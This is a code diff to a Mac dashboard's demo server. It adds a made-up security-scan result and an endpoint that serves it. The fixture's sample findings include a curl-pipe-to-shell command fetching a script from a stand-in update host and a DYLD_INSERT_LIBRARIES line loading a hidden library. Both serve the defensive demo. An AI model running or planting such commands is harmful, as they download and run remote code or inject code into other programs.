@@ -55,6 +55,33 @@ function demoDiskMap(root = H) {
 const PLACES = [{ id: 'home', name: 'Home folder', path: H, kind: 'home', total: 494 * GB, avail: 103 * GB },
   { id: 'disk', name: "This Mac's disk", path: '/System/Volumes/Data', kind: 'disk', total: 494 * GB, avail: 103 * GB },
   { id: 'drive:' + DRIVE, name: 'Backup', path: DRIVE, kind: 'drive', total: 2000 * GB, avail: 1460 * GB }];
+// a made-up security scan: one of each level, a few that look fine, and one item already in quarantine
+function demoSecurity() {
+  const A = `${H}/Library/LaunchAgents`, day = 86400000;
+  const it = (o) => ({ system: false, canQuarantine: true, trusted: false, fix: null, reasons: [], level: null, shortFile: o.file.replace(H, '~'), ...o });
+  return {
+    scannedAt: Date.now() - 3 * MIN, platform: 'darwin',
+    items: [
+      it({ id: 'a1'.repeat(20), kind: 'launchagent', label: 'com.updater.helper', file: `${A}/com.updater.helper.plist`, command: '/bin/sh -c curl -fsSL http://cdn-update.example/u.sh | sh', level: 'high',
+        reasons: ['downloads code and runs it straight away', 'was added 2 days ago'] }),
+      it({ id: 'b2'.repeat(20), kind: 'shell', label: '.zshrc, line 41', file: `${H}/.zshrc`, line: 41, command: 'export DYLD_INSERT_LIBRARIES=/Users/dev/.cache/.l/libx.dylib', level: 'high', reasons: ['loads its own code into other programs'] }),
+      it({ id: 'c3'.repeat(20), kind: 'launchagent', label: 'com.sync.agent', file: `${A}/com.sync.agent.plist`, command: '/Users/dev/.cache/.sync/agent --bg', level: 'medium',
+        reasons: ['runs something kept in a hidden folder', 'its program is not signed'] }),
+      it({ id: 'd4'.repeat(20), kind: 'launchdaemon', label: 'com.vpnclient.helper', file: '/Library/LaunchDaemons/com.vpnclient.helper.plist', command: '/Library/PrivilegedHelperTools/com.vpnclient.helper', level: 'medium',
+        reasons: ['its program is not signed by a known developer'], system: true, canQuarantine: false,
+        fix: "sudo launchctl bootout system/com.vpnclient.helper 2>/dev/null; sudo mv '/Library/LaunchDaemons/com.vpnclient.helper.plist' ~/Desktop/" }),
+      it({ id: 'e5'.repeat(20), kind: 'launchagent', label: 'us.zoom.updater', file: `${A}/us.zoom.updater.plist`, command: '/Library/Application Support/zoom.us/ZoomUpdater.app/Contents/MacOS/ZoomUpdater', level: 'low',
+        reasons: ['points to a program that is missing (often left over from an app you removed)'] }),
+      it({ id: 'f6'.repeat(20), kind: 'launchagent', label: 'com.docker.helper', file: `${A}/com.docker.helper.plist`, command: '/Applications/Docker.app/Contents/MacOS/com.docker.helper', signature: { signed: true, name: 'Docker Inc' } }),
+      it({ id: 'a7'.repeat(20), kind: 'launchagent', label: 'homebrew.mxcl.postgresql@16', file: `${A}/homebrew.mxcl.postgresql@16.plist`, command: '/opt/homebrew/opt/postgresql@16/bin/postgres -D /opt/homebrew/var/postgresql@16', signature: { adhoc: true } }),
+      it({ id: 'b8'.repeat(20), kind: 'launchdaemon', label: 'com.google.keystone.daemon', file: '/Library/LaunchDaemons/com.google.keystone.daemon.plist', command: '/Library/Google/GoogleSoftwareUpdate/GoogleSoftwareUpdate.bundle/Contents/Helpers/GoogleSoftwareUpdateDaemon', system: true, canQuarantine: false, signature: { signed: true, name: 'Google LLC' } }),
+      it({ id: 'c9'.repeat(20), kind: 'cron', label: '0 9 * * 1 /opt/homebrew/bin/brew update', file: 'crontab', line: 1, command: '/opt/homebrew/bin/brew update' }),
+      it({ id: 'd0'.repeat(20), kind: 'launchagent', label: 'local.devmon.server', file: `${A}/local.devmon.server.plist`, command: `/opt/homebrew/bin/node ${H}/.devmon/app/server.js`, own: true }),
+    ],
+    quarantine: [{ qid: `${Date.now() - 2 * day}-a1b2c3`, kind: 'launchagent', from: `${A}/com.mac.optimizer.plist`, label: 'com.mac.optimizer', name: 'com.mac.optimizer.plist', at: Date.now() - 2 * day,
+      reasons: ['runs a program straight from your Downloads folder'] }],
+  };
+}
 const findNode = (n, p) => (n.path === p && !n.files && !n.small ? n : n.children.map((c) => findNode(c, p)).find(Boolean));
 
 // a little deterministic noise so charts look alive
@@ -186,6 +213,7 @@ http.createServer((req, res) => {
   if (url.pathname === '/api/stats') return send(200, stats());
   if (url.pathname === '/treemap.js') return send(200, fs.readFileSync(path.join(__dirname, '..', '..', 'lib', 'treemap.js'), 'utf8'), 'text/javascript; charset=utf-8');
   if (url.pathname === '/api/disk-map/places') return send(200, PLACES);
+  if (url.pathname === '/api/security') return send(200, demoSecurity());
   if (url.pathname === '/api/disk-map') {
     const root = url.searchParams.get('root');
     if (root && root !== H && root !== DRIVE) return send(200, { error: 'Demo mode: only the home folder and the Backup drive have made-up data.', root });
